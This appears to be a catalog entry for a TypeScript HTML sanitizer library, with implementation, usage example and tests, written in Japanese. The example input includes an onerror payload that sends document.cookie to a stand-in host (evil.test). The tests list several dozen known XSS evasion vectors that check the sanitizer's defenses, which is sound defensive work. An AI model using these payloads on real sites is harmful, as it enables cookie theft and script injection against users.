@@ -1,0 +1,168 @@
+{
+  "schemaVersion": 2,
+  "id": "7cc50d98-32dc-47b6-b9f4-2bd826a08fa9",
+  "title": "HTML の無害化（許可した要素と属性だけ・危険な URL の拒否・閉じ忘れの補正・DOM 不要）",
+  "description": "利用者が書いたリッチテキスト・メール本文・CMS の入力を、許可した要素と属性だけに絞る。script / style / iframe / svg は中身ごと消し、on* 属性・style・id を落とし、href / src は実体参照と制御文字を解いてから javascript: / data: などを拒否する。閉じ忘れを閉じ、出力はすべてエスケープし直すので、通し直しても変わらない。\n前提・注意: 完全な HTML パーサーではない。許可する要素・属性は必要な最小限にし、ブラウザで表示する前にも CSP を併用する。class を許すと CSS による表示の偽装ができるので注意。DOM が使えるならブラウザ側では DOMPurify も検討する。\n動作環境: Node.js 20 以上 / Cloudflare Workers / Deno / ブラウザ（Web 標準 API のみ使用）。外部ライブラリ不要。\n検証: 単体テスト（tests/biz-*.test.ts）で境界値・異常系・攻撃的入力を検証済み。外部サービスへの実接続は未検証。\n出典: 本リポジトリで作成（scripts/catalog/biz-library）。",
+  "technologies": [
+    "TypeScript"
+  ],
+  "category": "Utilities",
+  "tags": [
+    "typescript",
+    "認証・セキュリティ",
+    "xss",
+    "sanitize",
+    "html",
+    "rich-text",
+    "authored"
+  ],
+  "files": [
+    {
+      "name": "htmlSanitize.ts",
+      "language": "typescript",
+      "code": "// 利用者が書いた HTML（リッチテキストの投稿・メール本文・CMS の入力）を、許可した要素と属性だけに絞る。DOM を使わないのでサーバーでも動く。\n// - 許可していない要素は外して中の文字だけ残す。script / style / iframe / svg などは中身ごと消す\n// - 属性は要素ごとの許可リストだけ。on*（イベント）・style・id・name は既定で落とす（XSS・DOM clobbering 対策）\n// - href / src は実体参照・制御文字を解いてからスキームを確かめる（javascript: / data: / vbscript: を拒否）\n// - 閉じ忘れは閉じ、余分な閉じタグは捨てる。出力の属性値・文字はすべてエスケープし直す\n// 表示側で innerHTML に入れる前に通す。完全な HTML パーサーではないので、許可する要素は必要な最小限にする。\n\nexport type SanitizeOptions = {\n  /** 要素 → 許可する属性。'*' は全要素共通 */\n  allowed?: Record<string, string[]>;\n  /** 許可するスキーム（相対 URL・# は常に可） */\n  schemes?: string[];\n  /** img の src に data:image/(png|gif|jpeg|webp) を許すか */\n  allowDataImages?: boolean;\n  /** a に付ける rel（外部リンクの tabnabbing・SEO スパム対策） */\n  linkRel?: string;\n  /** 出力の最大文字数（超えたら切って閉じる） */\n  maxLength?: number;\n};\n\nexport const DEFAULT_ALLOWED: Record<string, string[]> = {\n  '*': ['title', 'lang', 'dir'],\n  a: ['href', 'target'],\n  img: ['src', 'alt', 'width', 'height'],\n  td: ['colspan', 'rowspan'],\n  th: ['colspan', 'rowspan', 'scope'],\n  ol: ['start', 'reversed'],\n  ...Object.fromEntries(\n    'p br b strong i em u s del ins mark small sub sup ul li blockquote code pre h1 h2 h3 h4 h5 h6 hr table thead tbody tfoot tr caption span div figure figcaption'\n      .split(' ')\n      .map((t) => [t, []]),\n  ),\n};\n\nconst VOID = new Set(['br', 'hr', 'img', 'wbr']);\n/** 中身ごと消す要素（中が文字でもスクリプト・スタイル・別の文書として解釈されるもの） */\nconst DROP = new Set([\n  'script',\n  'style',\n  'iframe',\n  'frame',\n  'frameset',\n  'object',\n  'embed',\n  'applet',\n  'noscript',\n  'noembed',\n  'noframes',\n  'template',\n  'svg',\n  'math',\n  'xmp',\n  'plaintext',\n  'textarea',\n  'select',\n  'title',\n  'head',\n  'base',\n  'link',\n  'meta',\n  'form',\n]);\nconst URL_ATTRS = new Set(['href', 'src', 'cite', 'action', 'formaction', 'poster', 'background', 'xlink:href']);\n\nconst NAMED: Record<string, string> = {\n  amp: '&',\n  lt: '<',\n  gt: '>',\n  quot: '\"',\n  apos: \"'\",\n  nbsp: ' ',\n  colon: ':',\n  tab: '\\t',\n  newline: '\\n',\n  copy: '©',\n  reg: '®',\n  yen: '¥',\n  hellip: '…',\n  mdash: '—',\n  ndash: '–',\n  lpar: '(',\n  rpar: ')',\n  sol: '/',\n  bsol: '\\\\',\n  num: '#',\n  period: '.',\n  comma: ',',\n};\n\n/** 実体参照を解く（&#x6A; / &#106; / &colon; など。; の無い数値参照も解く: ブラウザと同じく javascript&#58 を : と読む） */\nexport function decodeEntities(s: string) {\n  return s.replace(/&(?:#[xX]([0-9a-fA-F]{1,6});?|#(\\d{1,7});?|([A-Za-z][A-Za-z0-9]{1,31});)/g, (m, hex: string, dec: string, name: string) => {\n    if (hex || dec) {\n      const cp = parseInt(hex ?? dec, hex ? 16 : 10);\n      return cp > 0 && cp <= 0x10ffff && !(cp >= 0xd800 && cp <= 0xdfff) ? String.fromCodePoint(cp) : '�';\n    }\n    return NAMED[name.toLowerCase()] ?? m;\n  });\n}\nconst escText = (s: string) => s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');\nconst escAttr = (s: string) => escText(s).replace(/\"/g, '&quot;').replace(/'/g, '&#39;');\n\nexport function isSafeUrl(raw: string, opts: { schemes?: string[]; allowDataImages?: boolean } = {}) {\n  // 制御文字・空白を除き、実体参照を解いてから判定する（\"java\\tscript:\"・\"&#106;avascript:\" 対策）\n  const v = decodeEntities(raw).replace(/[\\u0000-\\u0020\\u007f-\\u009f\\u200b-\\u200f\\u2028\\u2029\\ufeff]/g, '');\n  const m = /^([a-zA-Z][a-zA-Z0-9+.-]*):/.exec(v);\n  const schemes = opts.schemes ?? ['http', 'https', 'mailto', 'tel'];\n  // 相対 URL・# は可。//host（\\\\host も同じ）はプロトコル相対なので https を許すときだけ\n  if (!m) return !/^[/\\\\]{2}/.test(v) || schemes.includes('https');\n  const scheme = m[1]!.toLowerCase();\n  if (scheme === 'data') return !!opts.allowDataImages && /^data:image\\/(png|gif|jpeg|webp);base64,[A-Za-z0-9+/=]+$/i.test(v);\n  return schemes.includes(scheme);\n}\n\ntype Attr = { name: string; value: string };\n\nfunction parseAttrs(src: string): Attr[] {\n  const out: Attr[] = [];\n  let i = 0;\n  while (i < src.length) {\n    while (i < src.length && /[\\s/]/.test(src[i]!)) i++;\n    if (i >= src.length) break;\n    let name = '';\n    while (i < src.length && !/[\\s\"'>/=]/.test(src[i]!)) name += src[i++];\n    if (!name) {\n      i++;\n      continue;\n    }\n    while (i < src.length && /\\s/.test(src[i]!)) i++;\n    let value = '';\n    if (src[i] === '=') {\n      i++;\n      while (i < src.length && /\\s/.test(src[i]!)) i++;\n      const q = src[i];\n      if (q === '\"' || q === \"'\") {\n        const end = src.indexOf(q, i + 1);\n        value = src.slice(i + 1, end < 0 ? src.length : end);\n        i = end < 0 ? src.length : end + 1;\n      } else {\n        while (i < src.length && !/\\s/.test(src[i]!)) value += src[i++];\n      }\n    }\n    out.push({ name: name.toLowerCase(), value: decodeEntities(value) });\n  }\n  return out;\n}\n\n/** タグの終わり（引用符の中の > は飛ばす） */\nfunction tagEnd(html: string, from: number) {\n  let q: string | null = null;\n  for (let i = from; i < html.length; i++) {\n    const c = html[i]!;\n    if (q) {\n      if (c === q) q = null;\n    } else if (c === '\"' || c === \"'\") {\n      // 属性値の先頭の引用符だけを数える（= の直後）\n      if (/=\\s*$/.test(html.slice(Math.max(from, i - 8), i))) q = c;\n    } else if (c === '>') return i;\n  }\n  return -1;\n}\n\nexport function sanitizeHtml(html: string, opts: SanitizeOptions = {}): string {\n  const allowed = opts.allowed ?? DEFAULT_ALLOWED;\n  const common = new Set(allowed['*'] ?? []);\n  const rel = opts.linkRel ?? 'noopener noreferrer nofollow';\n  const max = opts.maxLength ?? Infinity;\n  const out: string[] = [];\n  let len = 0;\n  const stack: string[] = [];\n  const emit = (s: string) => {\n    out.push(s);\n    len += s.length;\n  };\n  let i = 0;\n  while (i < html.length && len < max) {\n    const lt = html.indexOf('<', i);\n    if (lt < 0) {\n      emit(escText(decodeEntities(html.slice(i))));\n      break;\n    }\n    if (lt > i) emit(escText(decodeEntities(html.slice(i, lt))));\n    i = lt;\n    if (html.startsWith('<!--', i)) {\n      const end = html.indexOf('-->', i + 4);\n      i = end < 0 ? html.length : end + 3;\n      continue;\n    }\n    const m = /^<(\\/?)([A-Za-z][A-Za-z0-9:-]*)/.exec(html.slice(i, i + 64));\n    if (!m) {\n      if (html[i + 1] === '!' || html[i + 1] === '?' || (html[i + 1] === '/' && html[i + 2] !== undefined)) {\n        // <!DOCTYPE> / <?xml ?> / </3> などは捨てる\n        const end = html.indexOf('>', i);\n        i = end < 0 ? html.length : end + 1;\n      } else {\n        emit('&lt;');\n        i++;\n      }\n      continue;\n    }\n    const closing = m[1] === '/';\n    const name = m[2]!.toLowerCase();\n    const end = tagEnd(html, i + m[0].length);\n    if (end < 0) break; // 閉じていないタグ以降は捨てる\n    const attrSrc = html.slice(i + m[0].length, end);\n    i = end + 1;\n    if (!closing && DROP.has(name)) {\n      if (!/\\/\\s*$/.test(attrSrc)) {\n        const close = new RegExp(`</${name}\\\\s*>`, 'i').exec(html.slice(i));\n        i = close ? i + close.index + close[0].length : html.length;\n      }\n      continue;\n    }\n    if (!(name in allowed)) continue; // 許可していない要素: タグだけ外す\n    if (closing) {\n      const at = stack.lastIndexOf(name);\n      if (at < 0) continue;\n      while (stack.length > at) emit(`</${stack.pop()}>`);\n      continue;\n    }\n    const keep = new Set([...common, ...(allowed[name] ?? [])]);\n    const attrs: string[] = [];\n    const seen = new Set<string>();\n    for (const a of parseAttrs(attrSrc)) {\n      if (seen.has(a.name) || !keep.has(a.name) || a.name.startsWith('on')) continue;\n      seen.add(a.name);\n      if (URL_ATTRS.has(a.name) && !isSafeUrl(a.value, { schemes: opts.schemes, allowDataImages: name === 'img' && opts.allowDataImages })) continue;\n      if (name === 'a' && a.name === 'target') {\n        if (a.value !== '_blank') continue;\n      }\n      if (/^(width|height|colspan|rowspan|start)$/.test(a.name) && !/^\\d{1,4}$/.test(a.value)) continue;\n      attrs.push(` ${a.name}=\"${escAttr(a.value)}\"`);\n    }\n    if (name === 'a' && attrs.some((x) => x.startsWith(' href=')) && rel) attrs.push(` rel=\"${escAttr(rel)}\"`);\n    if (name === 'img' && !attrs.some((x) => x.startsWith(' src='))) continue; // src の無い img は出さない\n    emit(`<${name}${attrs.join('')}>`);\n    if (!VOID.has(name)) stack.push(name);\n  }\n  while (stack.length) out.push(`</${stack.pop()}>`);\n  const s = out.join('');\n  if (len <= max) return s;\n  // 長さ超過: タグの途中で切らないように最後のタグの前まで戻し、もう一度通して閉じタグを補う（出力は通し直しても変わらない）\n  const cut = s.slice(0, max);\n  return sanitizeHtml(cut.lastIndexOf('<') > cut.lastIndexOf('>') ? cut.slice(0, cut.lastIndexOf('<')) : cut, { ...opts, maxLength: Infinity });\n}\n\n/** タグをすべて外した文字だけ（通知文・検索用の本文・要約の入力） */\nexport function stripTags(html: string) {\n  return sanitizeHtml(html, { allowed: {} }).replace(/&lt;/g, '<').replace(/&gt;/g, '>').replace(/&amp;/g, '&');\n}\n",
+      "role": "implementation"
+    },
+    {
+      "name": "example.ts",
+      "language": "typescript",
+      "code": "import { DEFAULT_ALLOWED, sanitizeHtml, stripTags } from './htmlSanitize';\n\n// 掲示板の投稿（リッチテキストエディターの出力）を保存前・表示前に通す\nconst posted = `<p>来週の<b>勉強会</b>は<a href=\"https://example.com/event\" onclick=\"steal()\">こちら</a></p>\n<img src=x onerror=\"fetch('https://evil.test/?c='+document.cookie)\">\n<script>alert('xss')</script>`;\n\nconsole.log(sanitizeHtml(posted));\n// <p>来週の<b>勉強会</b>は<a href=\"https://example.com/event\" rel=\"noopener noreferrer nofollow\">こちら</a></p>\n// <img src=\"x\">\n\n// class を使うエディター（コードの色分けなど）だけ許す\nconst html = sanitizeHtml(posted, { allowed: { ...DEFAULT_ALLOWED, code: ['class'], span: ['class'] }, maxLength: 20_000 });\n\n// 通知メール・一覧の抜粋は文字だけで\nconsole.log(stripTags(posted).slice(0, 40));\nvoid html;\n",
+      "role": "example"
+    },
+    {
+      "name": "htmlSanitize.test.ts",
+      "language": "typescript",
+      "code": "import { describe, expect, it } from 'vitest';\nimport { decodeEntities, isSafeUrl, sanitizeHtml, stripTags } from './htmlSanitize';\n\n// よく知られた XSS の入力（OWASP の XSS Filter Evasion Cheat Sheet などの型）\nconst VECTORS = [\n  '<script>alert(1)</script>',\n  '<SCRIPT SRC=//evil.test/x.js></SCRIPT>',\n  '<img src=x onerror=alert(1)>',\n  '<img src=\"x\" onerror=\"alert(1)\">',\n  '<IMG \"\"\"><SCRIPT>alert(\"XSS\")</SCRIPT>\">',\n  '<a href=\"javascript:alert(1)\">x</a>',\n  '<a href=\"JaVaScRiPt:alert(1)\">x</a>',\n  '<a href=\"java\\tscript:alert(1)\">x</a>',\n  '<a href=\"&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;alert(1)\">x</a>',\n  '<a href=\"&#x6A;avascript&colon;alert(1)\">x</a>',\n  '<a href=\"javascript&#58alert(1)\">x</a>',\n  '<a href=\" &#14;  javascript:alert(1)\">x</a>',\n  '<a href=\"vbscript:msgbox(1)\">x</a>',\n  '<a href=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">x</a>',\n  '<svg onload=alert(1)><script>alert(2)</script></svg>',\n  '<math><mtext><img src=x onerror=alert(1)></mtext></math>',\n  '<iframe src=\"javascript:alert(1)\"></iframe>',\n  '<body onload=alert(1)>',\n  '<div style=\"background:url(javascript:alert(1))\">x</div>',\n  '<p onclick=\"alert(1)\">x</p>',\n  '<a href=\"x\" onmouseover=\"alert(1)\">x</a>',\n  '<<script>alert(1);//<</script>',\n  '<scr<script>ipt>alert(1)</script>',\n  '<img src=x:alert(1) onerror=eval(src)>',\n  '<a title=\"x\" href=\"javascript:alert(1)\" title=\"y\">x</a>',\n  \"<a title='a\\\"b' onclick=alert(1)>x</a>\",\n  '<img src=\"x\" alt=\"a>b\" onerror=\"alert(1)\">',\n  '<style>@import \"javascript:alert(1)\";</style>',\n  '<form action=\"javascript:alert(1)\"><input type=submit></form>',\n  '<object data=\"javascript:alert(1)\"></object>',\n  '<template><img src=x onerror=alert(1)></template>',\n  '<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\"></noscript>',\n  '<textarea><script>alert(1)</script></textarea>',\n  '<a id=\"cookie\" name=\"cookie\">clobber</a>',\n  '<!--><script>alert(1)</script>-->',\n  '<![CDATA[<script>alert(1)</script>]]>',\n];\n\ndescribe('sanitizeHtml', () => {\n  it.each(VECTORS)('危険な入力を無害にする: %s', (v) => {\n    const out = sanitizeHtml(v);\n    expect(out).not.toMatch(/<\\s*(script|iframe|svg|math|object|embed|style|form|body|template|noscript|textarea)/i);\n    expect(out).not.toMatch(/\\son[a-z]+\\s*=/i);\n    expect(out).not.toMatch(/(href|src|action)=\"\\s*(javascript|vbscript|data|x):/i);\n    expect(out).not.toMatch(/\\s(style|id|name)=/i);\n    expect(sanitizeHtml(out)).toBe(out); // もう一度通しても変わらない\n  });\n  it('許可した要素・属性はそのまま、それ以外はタグだけ外して文字を残す', () => {\n    expect(sanitizeHtml('<p class=\"x\">こんにちは <b>太字</b> <blink>点滅</blink></p>')).toBe('<p>こんにちは <b>太字</b> 点滅</p>');\n    expect(sanitizeHtml('<a href=\"https://example.com/?a=1&b=2\" target=\"_blank\" title=\"例\">リンク</a>')).toBe(\n      '<a href=\"https://example.com/?a=1&amp;b=2\" target=\"_blank\" title=\"例\" rel=\"noopener noreferrer nofollow\">リンク</a>',\n    );\n    expect(sanitizeHtml('<a href=\"/docs#a\" target=\"_top\">x</a>')).toBe('<a href=\"/docs#a\" rel=\"noopener noreferrer nofollow\">x</a>');\n    expect(sanitizeHtml('<img src=\"/a.png\" alt=\"図\" width=\"100\" height=\"10%\">')).toBe('<img src=\"/a.png\" alt=\"図\" width=\"100\">');\n  });\n  it('危険な要素は中身ごと消す', () => {\n    expect(sanitizeHtml('前<script>var x = \"<b>\";</script>後')).toBe('前後');\n    expect(sanitizeHtml('前<style>p{color:red}</style>後')).toBe('前後');\n    expect(sanitizeHtml('前<script>閉じない')).toBe('前');\n  });\n  it('閉じ忘れを閉じ、余分な閉じタグを捨て、入れ子の順を直す', () => {\n    expect(sanitizeHtml('<ul><li>a<li>b')).toBe('<ul><li>a<li>b</li></li></ul>');\n    expect(sanitizeHtml('</p>x</b>')).toBe('x');\n    expect(sanitizeHtml('<b><i>x</b>y</i>')).toBe('<b><i>x</i></b>y');\n    expect(sanitizeHtml('a<br>b<br/>c<hr>')).toBe('a<br>b<br>c<hr>');\n  });\n  it('文字は実体参照を解いてからエスケープし直す（二重にエスケープしない）', () => {\n    expect(sanitizeHtml('1 &lt; 2 &amp;&amp; 3 > 2 &copy; &unknown; < x')).toBe('1 &lt; 2 &amp;&amp; 3 &gt; 2 © &amp;unknown; &lt; x');\n    expect(sanitizeHtml('<p title=\"&quot;&#39;\">x</p>')).toBe('<p title=\"&quot;&#39;\">x</p>');\n  });\n  it('コメント・DOCTYPE・処理命令を捨てる', () => {\n    expect(sanitizeHtml('<!DOCTYPE html><?xml version=\"1.0\"?><!-- c --><p>x</p>')).toBe('<p>x</p>');\n  });\n  it('data:image は img だけ・指定したときだけ', () => {\n    const png = '<img src=\"data:image/png;base64,iVBORw0KGgo=\">';\n    expect(sanitizeHtml(png)).toBe('');\n    expect(sanitizeHtml(png, { allowDataImages: true })).toBe(png);\n    expect(sanitizeHtml('<img src=\"data:image/svg+xml;base64,PHN2Zz4=\">', { allowDataImages: true })).toBe('');\n    expect(sanitizeHtml('<a href=\"data:image/png;base64,iVBORw0KGgo=\">x</a>', { allowDataImages: true })).toBe('<a>x</a>');\n  });\n  it('許可リストを差し替えられる', () => {\n    const out = sanitizeHtml('<p class=\"note\">x</p><b>y</b>', { allowed: { p: ['class'] } });\n    expect(out).toBe('<p class=\"note\">x</p>y');\n    expect(sanitizeHtml('<a href=\"ftp://x\">x</a>', { schemes: ['ftp'] })).toBe('<a href=\"ftp://x\" rel=\"noopener noreferrer nofollow\">x</a>');\n  });\n  it('maxLength で切っても壊れた HTML にしない', () => {\n    const out = sanitizeHtml('<p>' + 'あ'.repeat(50) + '<b>太字</b>' + 'い'.repeat(50) + '</p>', { maxLength: 60 });\n    expect(out.length).toBeLessThanOrEqual(70);\n    expect(out.startsWith('<p>')).toBe(true);\n    expect(out.endsWith('</p>')).toBe(true);\n    expect(sanitizeHtml(out)).toBe(out);\n  });\n});\n\ndescribe('isSafeUrl / decodeEntities / stripTags', () => {\n  it('URL の判定', () => {\n    for (const ok of ['https://a.test', 'http://a.test', 'mailto:a@b.test', 'tel:0312345678', '/path', 'rel/path', '#top', '?q=1', '//cdn.test/x'])\n      expect(isSafeUrl(ok), ok).toBe(true);\n    for (const ng of [\n      'javascript:x',\n      ' javascript:x',\n      'java\\nscript:x',\n      '\\u0000javascript:x',\n      'JAVASCRIPT:x',\n      'vbscript:x',\n      'data:text/html,x',\n      'file:///etc/passwd',\n      'jav&#x09;ascript:x',\n    ])\n      expect(isSafeUrl(ng), ng).toBe(false);\n    expect(isSafeUrl('//cdn.test/x', { schemes: ['http'] })).toBe(false);\n  });\n  it('実体参照', () => {\n    expect(decodeEntities('&#106;&#x61;&#X76;&colon;&amp;&lt;&#0;&#xD800;&#1114112;')).toBe('jav:&<���');\n  });\n  it('stripTags は文字だけを返す', () => {\n    expect(stripTags('<p>a &amp; <b>b</b></p><script>x</script><br>c &lt;d&gt;')).toBe('a & bc <d>');\n  });\n});\n",
+      "role": "test"
+    }
+  ],
+  "favorite": false,
+  "createdAt": "2026-11-25T14:26:16.366Z",
+  "updatedAt": "2026-11-25T14:26:55.920Z",
+  "revision": 2,
+  "reuse": {
+    "status": "ready",
+    "purpose": "利用者が書いたリッチテキスト・メール本文・CMS の入力を、許可した要素と属性だけに絞る。script / style / iframe / svg は中身ごと消し、on* 属性・style・id を落とし、href / src は実体参照と制御文字を解いてから javascript: / data: などを拒否する。閉じ忘れを閉じ、出力はすべてエスケープし直すので、通し直しても変わらない。",
+    "useCases": [
+      "HTML の無害化（許可した要素と属性だけ・危険な URL の拒否・閉じ忘れの補正・DOM 不要）が必要な案件の実装で。",
+      "利用者が書いたリッチテキスト・メール本文・CMS の入力を、許可した要素と属性だけに絞る。script / style / iframe / svg は中身ごと消し、on* 属性・style・id を落とし、href / src は実体参照と制御文字を解いてから javascript: / data: などを拒否する。閉じ忘れを閉じ、出力はすべてエスケープし直すので、通し直しても変わらない。"
+    ],
+    "notFor": [
+      "実績のある専用ライブラリ／公式 SDK が使える場合の無条件な置き換え",
+      "法令・税務・セキュリティの最終判断（利用先で確認する）"
+    ],
+    "aliases": [
+      "htmlSanitize",
+      "認証・セキュリティ",
+      "サニタイズ",
+      "サニタイザー",
+      "XSS 対策",
+      "DOMPurify",
+      "sanitize-html",
+      "HTML の無害化",
+      "innerHTML",
+      "タグの除去",
+      "xss",
+      "sanitize",
+      "html",
+      "rich-text"
+    ],
+    "runtime": "universal",
+    "ssr": "compatible",
+    "dependencies": [],
+    "requirements": [
+      "Web 標準 API（fetch / crypto.subtle / URL）が使える環境（Node.js 20 以上など）。"
+    ],
+    "exports": [
+      {
+        "file": "htmlSanitize.ts",
+        "name": "SanitizeOptions",
+        "declaration": "export type SanitizeOptions = {\n  /** 要素 → 許可する属性。'*' は全要素共通 */\n  allowed?: Record<string, string[]>;\n  /** 許可するスキーム（相対 URL・# は常に可） */\n  schemes?: string[];\n  /** img の src に data:image/(png|gif|jpeg|webp) を許すか */\n  allowDataImages?: boolean;\n  /** a に付ける rel（外部リンクの tabnabbing・SEO スパム対策） */\n  linkRel?: string;\n  /** 出力の最大文字数（超えたら切って閉じる） */\n  maxLength?: number;\n};"
+      },
+      {
+        "file": "htmlSanitize.ts",
+        "name": "DEFAULT_ALLOWED",
+        "declaration": "export const DEFAULT_ALLOWED: Record<string, string[]>"
+      },
+      {
+        "file": "htmlSanitize.ts",
+        "name": "decodeEntities",
+        "declaration": "export function decodeEntities(s: string);"
+      },
+      {
+        "file": "htmlSanitize.ts",
+        "name": "isSafeUrl",
+        "declaration": "export function isSafeUrl(raw: string, opts: { schemes?: string[]; allowDataImages?: boolean } = {});"
+      },
+      {
+        "file": "htmlSanitize.ts",
+        "name": "sanitizeHtml",
+        "declaration": "export function sanitizeHtml(html: string, opts: SanitizeOptions = {}): string;"
+      },
+      {
+        "file": "htmlSanitize.ts",
+        "name": "stripTags",
+        "declaration": "export function stripTags(html: string);"
+      }
+    ],
+    "exampleFiles": [
+      "example.ts"
+    ],
+    "steps": [
+      "対象プロジェクトの設計・規約・既存の認証/ログ方針を確認する。",
+      "実装ファイル htmlSanitize.ts を同じフォルダへ配置し、import パスを調整する。",
+      "example.ts を参考に呼び出しを組み込む。",
+      "前提・注意に書かれた制約（保存先・上限・外部サービス設定）を満たす。"
+    ],
+    "adaptations": [
+      "配置先・import パス・エラー型を対象プロジェクトの規約に合わせる。",
+      "ログ出力・環境変数の取得方法を対象環境に合わせる。"
+    ],
+    "invariants": [
+      "セキュリティ上の検証（署名・有効期限・許可リスト・エスケープ）を弱めない。",
+      "入力が不正な場合は黙って成功させず、例外または明示的な失敗を返す。"
+    ],
+    "limitations": [
+      "完全な HTML パーサーではない。許可する要素・属性は必要な最小限にし、ブラウザで表示する前にも CSP を併用する。class を許すと CSS による表示の偽装ができるので注意。DOM が使えるならブラウザ側では DOMPurify も検討する。",
+      "外部サービスとの実接続・負荷条件は利用先で確認する。"
+    ],
+    "checks": [
+      "対象プロジェクトの型チェック・ビルドを実行する。",
+      "同梱のテスト（htmlSanitize.test.ts）を利用先のvitestで実行する。",
+      "使用例（example.ts）の入出力を確認する。",
+      "本番相当の設定値（鍵・URL・上限）で、異常系（不正入力・期限切れ・外部障害）を確認する。"
+    ]
+  },
+  "source": {
+    "path": "scripts/catalog/biz-library/htmlSanitize.ts",
+    "commit": null,
+    "sha256": "80d28cd183e31d608eed0f37ba50caf1f552174617991093336839c1545588f7",
+    "modified": false
+  },
+  "provenance": [
+    {
+      "file": "htmlSanitize.ts",
+      "path": "scripts/catalog/biz-library/htmlSanitize.ts",
+      "commit": null,
+      "note": "本リポジトリで作成。"
+    }
+  ],
+  "verification": {
+    "fingerprint": "cad3e35f8632f38355176bfc5c8ef1fcc7d5959f094ea75fe9acf160a7cdab39",
+    "checkedAt": "2026-11-25T14:28:03.527Z",
+    "checks": [
+      {
+        "kind": "unit",
+        "environment": "Node v24.12.0; vitest; 同梱テストを実装と同じ階層へ展開して実行",
+        "command": "npm run catalog:test-snippets",
+        "checkedAt": "2026-11-25T14:27:53.938Z"
+      },
+      {
+        "kind": "typecheck",
+        "environment": "Node v24.12.0; TypeScript 5.9; React 19.2 types; all implementation and example files",
+        "command": "npm run check:snippets",
+        "checkedAt": "2026-11-25T14:28:03.527Z"
+      }
+    ]
+  }
+}
